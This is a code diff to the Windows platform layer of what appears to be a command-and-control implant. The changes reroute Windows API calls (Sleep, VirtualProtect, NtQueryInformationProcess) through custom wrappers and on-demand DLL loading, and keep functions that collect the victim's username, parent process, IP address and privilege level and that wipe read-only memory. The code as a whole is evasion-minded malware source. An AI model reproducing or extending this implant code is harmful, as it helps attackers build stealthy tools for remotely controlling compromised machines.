@@ -54,6 +54,8 @@ size_t c2_platform_bof_dependency(char *out, size_t cap) {
 int c2_platform_username(char *out, size_t cap) {
   if (out == NULL || cap == 0)
     return -1;
+  if (c2_win_api_ensure(C2_WIN_API_ADVAPI32) != 0)
+    return -1;
   char user[128];
   DWORD n = (DWORD)sizeof(user);
   if (!c2_wa.get_user_name_a(user, &n)) {
@@ -82,8 +84,6 @@ typedef struct {
   ULONG_PTR InheritedFromUniqueProcessId;
 } c2_process_basic_information;
 
-typedef LONG(NTAPI *c2_nt_query_info_fn)(HANDLE, ULONG, PVOID, ULONG, PULONG);
-
 void c2_platform_process_facts(c2_process_facts *out) {
   if (out == NULL)
     return;
@@ -95,20 +95,12 @@ void c2_platform_process_facts(c2_process_facts *out) {
   if (cmdline != NULL)
     snprintf(out->cmdline, sizeof(out->cmdline), "%s", cmdline);
 
-  void *ntdll = c2_win_module_find_hash(C2_HASH_MOD_NTDLL);
-  c2_nt_query_info_fn query =
-      ntdll != NULL ? (c2_nt_query_info_fn)c2_win_module_symbol_hash(
-                          ntdll, C2_HASH_NTQUERYINFORMATIONPROCESS, 0)
-                    : NULL;
-  if (query != NULL) {
-    c2_process_basic_information pbi;
-    ULONG returned = 0;
-    if (query(GetCurrentProcess(), 0, &pbi, (ULONG)sizeof(pbi), &returned) ==
-            0 &&
-        pbi.InheritedFromUniqueProcessId != 0) {
-      out->has_ppid = 1;
-      out->ppid = (int64_t)pbi.InheritedFromUniqueProcessId;
-    }
+  c2_process_basic_information pbi;
+  uint32_t returned = 0;
+  if (c2_win_query_process_basic(&pbi, (uint32_t)sizeof(pbi), &returned) == 0 &&
+      pbi.InheritedFromUniqueProcessId != 0) {
+    out->has_ppid = 1;
+    out->ppid = (int64_t)pbi.InheritedFromUniqueProcessId;
   }
 }
 
@@ -135,6 +127,8 @@ static int adapter_ipv4(IP_ADAPTER_ADDRESSES *addrs, char *out, size_t cap) {
 
 int c2_platform_primary_ip(char *out, size_t cap) {
   if (out == NULL || cap == 0)
+    return -1;
+  if (c2_win_api_ensure(C2_WIN_API_IPHLPAPI) != 0)
     return -1;
   ULONG size = 0;
   DWORD flags = GAA_FLAG_SKIP_ANYCAST | GAA_FLAG_SKIP_MULTICAST |
@@ -186,6 +180,11 @@ int c2_platform_os_version(char *out, size_t cap) {
 }
 
 int c2_platform_is_elevated(void) {
+  int native = c2_win_token_elevated();
+  if (native >= 0)
+    return native;
+  if (c2_win_api_ensure(C2_WIN_API_ADVAPI32) != 0)
+    return 0;
   HANDLE token = NULL;
   if (!c2_wa.open_process_token(GetCurrentProcess(), TOKEN_QUERY, &token))
     return 0;
@@ -198,7 +197,7 @@ int c2_platform_is_elevated(void) {
 }
 
 void c2_platform_sleep_ms(uint32_t ms) {
-  Sleep((DWORD)ms);
+  c2_win_sleep_ms(ms);
 }
 
 uint64_t c2_platform_monotonic_ms(void) {
@@ -211,6 +210,8 @@ int c2_platform_random(uint8_t *buf, size_t len) {
   if (len == 0)
     return 0;
   if (len > 0xffffffffu)
+    return -1;
+  if (c2_win_api_ensure(C2_WIN_API_BCRYPT) != 0)
     return -1;
   NTSTATUS status = c2_wa.bcrypt_gen_random(NULL, buf, (ULONG)len,
                                             BCRYPT_USE_SYSTEM_PREFERRED_RNG);
@@ -243,6 +244,22 @@ static uint32_t attributes_to_mode(DWORD attr) {
 c2_status c2_fs_stat_path(const char *path, c2_fs_stat *out) {
   if (path == NULL || out == NULL)
     return C2_ERR_ARG;
+  c2_win_file_stat ws;
+  if (c2_win_stat_file(path, &ws) == 0) {
+    memset(out, 0, sizeof(*out));
+    out->mode = attributes_to_mode(ws.attributes);
+    out->is_dir = (ws.attributes & FILE_ATTRIBUTE_DIRECTORY) != 0;
+    out->is_symlink = (ws.attributes & FILE_ATTRIBUTE_REPARSE_POINT) != 0;
+    out->is_regular = !out->is_dir;
+    out->size = ws.size;
+    ULARGE_INTEGER u;
+    u.QuadPart = (uint64_t)ws.last_write_filetime;
+    FILETIME ft;
+    ft.dwLowDateTime = u.LowPart;
+    ft.dwHighDateTime = u.HighPart;
+    out->mtime = filetime_to_unix(ft);
+    return C2_OK;
+  }
   DWORD attr = GetFileAttributesA(path);
   if (attr == INVALID_FILE_ATTRIBUTES)
     return C2_ERR_IO;
@@ -272,9 +289,36 @@ c2_status c2_fs_stat_path(const char *path, c2_fs_stat *out) {
   return C2_OK;
 }
 
+typedef struct {
+  const char *path;
+  size_t len;
+  c2_dir_cb cb;
+  void *ctx;
+} win_dir_list_ctx;
+
+static int win_dir_emit(void *vctx, const char *name) {
+  win_dir_list_ctx *lc = (win_dir_list_ctx *)vctx;
+  char full[C2_PATH_MAX];
+  int m = snprintf(full, sizeof(full), "%s%s%s", lc->path,
+                   (lc->len > 0 && (lc->path[lc->len - 1] == '\\' ||
+                                    lc->path[lc->len - 1] == '/'))
+                       ? ""
+                       : "\\",
+                   name);
+  if (m < 0 || (size_t)m >= sizeof(full))
+    return 0;
+  c2_fs_stat sb;
+  if (c2_fs_stat_path(full, &sb) != C2_OK)
+    return 0;
+  return lc->cb(lc->ctx, name, &sb);
+}
+
 c2_status c2_fs_list_dir(const char *path, c2_dir_cb cb, void *ctx) {
   if (path == NULL || cb == NULL)
     return C2_ERR_ARG;
+  win_dir_list_ctx lc = {path, strlen(path), cb, ctx};
+  if (c2_win_list_dir(path, win_dir_emit, &lc) == 1)
+    return C2_OK;
   char pattern[C2_PATH_MAX];
   size_t len = strlen(path);
   int n = snprintf(
@@ -377,9 +421,9 @@ void c2_platform_wipe_rodata(void *ptr, size_t len) {
   uintptr_t start = addr & ~(page - 1);
   uintptr_t end = (addr + len + page - 1) & ~(page - 1);
   DWORD old = 0;
-  if (!VirtualProtect((void *)start, (SIZE_T)(end - start), PAGE_READWRITE,
+  if (!c2_win_protect((void *)start, (SIZE_T)(end - start), PAGE_READWRITE,
                       &old))
     return;
   memset(ptr, 0, len);
-  (void)VirtualProtect((void *)start, (SIZE_T)(end - start), old, &old);
+  (void)c2_win_protect((void *)start, (SIZE_T)(end - start), old, &old);
 }
